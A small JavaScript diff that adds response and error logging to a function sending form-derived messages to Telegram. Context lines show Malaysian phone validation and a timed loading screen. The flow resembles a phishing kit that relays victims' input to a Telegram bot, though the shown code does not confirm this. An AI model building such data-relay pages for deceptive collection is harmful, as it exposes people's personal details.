@@ -29,7 +29,15 @@ function sendToTelegram(message) {
       text: message,
       parse_mode: "Markdown",
     }),
-  });
+  })
+    .then(async (res) => {
+      console.log("Telegram Status:", res.status);
+      console.log("Telegram Response:", await res.text());
+      return res;
+    })
+    .catch((err) => {
+      console.error("Telegram Error:", err);
+    });
 }
 
 function validateMalaysiaPhone(input) {
@@ -89,7 +97,7 @@ document
     sendToTelegram(message).catch((err) => {
       console.log("Telegram Error:", err);
     });
-    
+
     setTimeout(() => {
       document.getElementById("loadingScreen").style.display = "none";
       showPage("page2");
